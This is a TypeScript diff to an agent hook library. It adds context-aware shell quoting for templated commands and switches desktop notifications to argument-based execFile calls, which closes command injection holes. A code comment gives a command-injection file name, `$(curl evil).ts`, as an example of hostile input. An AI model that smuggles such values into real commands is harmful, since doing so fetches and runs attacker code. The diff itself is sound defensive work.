@@ -1,3 +1,4 @@
+import { execFile } from 'node:child_process'
 import type { Decision, HookContext, HookEvent, HookHandler, MaybePromise } from './types.js'
 
 /**
@@ -11,6 +12,35 @@ function template(s: string, ev: HookEvent): string {
     const v = (ev as unknown as Record<string, unknown>)[k]
     return typeof v === 'string' ? v : v === undefined ? '' : JSON.stringify(v)
   })
+}
+
+/**
+ * Fill in a shell command. The values come from the agent, so a file called
+ * `$(curl evil).ts` must stay a file name: each one is quoted for the spot it
+ * lands in. POSIX shells only; cmd.exe has no quoting that is safe everywhere.
+ */
+export function shellTemplate(cmd: string, ev: HookEvent): string {
+  let quote = ''
+  let out = ''
+  for (let i = 0; i < cmd.length; i++) {
+    const ch = cmd[i]!
+    const slot = ch === '{' ? /^\{\{\w+\}\}/.exec(cmd.slice(i))?.[0] : undefined
+    if (slot) {
+      const v = template(slot, ev)
+      if (quote === '"') out += v.replace(/[\\"$`]/g, '\\$&')
+      else if (quote === "'") out += v.replace(/'/g, `'\\''`)
+      else out += /^[\w@%+=:,./-]*$/.test(v) ? v : `'${v.replace(/'/g, `'\\''`)}'`
+      i += slot.length - 1
+      continue
+    }
+    if (ch === '\\' && quote !== "'") {
+      out += ch + (cmd[++i] ?? '')
+      continue
+    }
+    if (ch === '"' || ch === "'") quote = quote === ch ? '' : quote || ch
+    out += ch
+  }
+  return out
 }
 
 /** Block the action. On agents that can't block this event, degrades to a warning. */
@@ -67,7 +97,7 @@ export interface ShellOptions {
  */
 export function shell(cmd: string, opts: ShellOptions = {}): HookHandler {
   return async (ev, ctx) => {
-    const resolved = template(cmd, ev)
+    const resolved = process.platform === 'win32' ? template(cmd, ev) : shellTemplate(cmd, ev)
     const res = await ctx.exec(resolved, { cwd: opts.cwd ?? ev.cwd, timeoutMs: opts.timeoutMs })
     if (res.code !== 0 && opts.denyOnFailure) {
       return { kind: 'deny', reason: (res.stderr || res.stdout || `\`${resolved}\` exited ${res.code}`).trim() }
@@ -101,6 +131,13 @@ export interface NotifyOptions {
   webhook?: string
 }
 
+/** Best effort: a missing notifier is not a hook failure. */
+function launch(file: string, args: string[]): Promise<void> {
+  return new Promise((done) => {
+    execFile(file, args, { timeout: 5_000 }, () => done())
+  })
+}
+
 /** Send a notification. Desktop uses osascript/notify-send; no dependencies. */
 export function notify(message: string, opts: NotifyOptions = {}): HookHandler {
   return async (ev, ctx) => {
@@ -128,11 +165,12 @@ export function notify(message: string, opts: NotifyOptions = {}): HookHandler {
       }
       return undefined
     }
-    const esc = (s: string) => s.replace(/"/g, '\\"')
+    // Passed as arguments, never through a shell: the text can quote the agent.
     if (process.platform === 'darwin') {
-      await ctx.exec(`osascript -e 'display notification "${esc(text)}" with title "${esc(title)}"'`)
+      const script = ['on run argv', 'display notification (item 1 of argv) with title (item 2 of argv)', 'end run']
+      await launch('osascript', [...script.flatMap((l) => ['-e', l]), text, title])
     } else if (process.platform === 'linux') {
-      await ctx.exec(`notify-send "${esc(title)}" "${esc(text)}"`)
+      await launch('notify-send', ['--', title, text])
     } else {
       ctx.log(`${title}: ${text}`)
     }
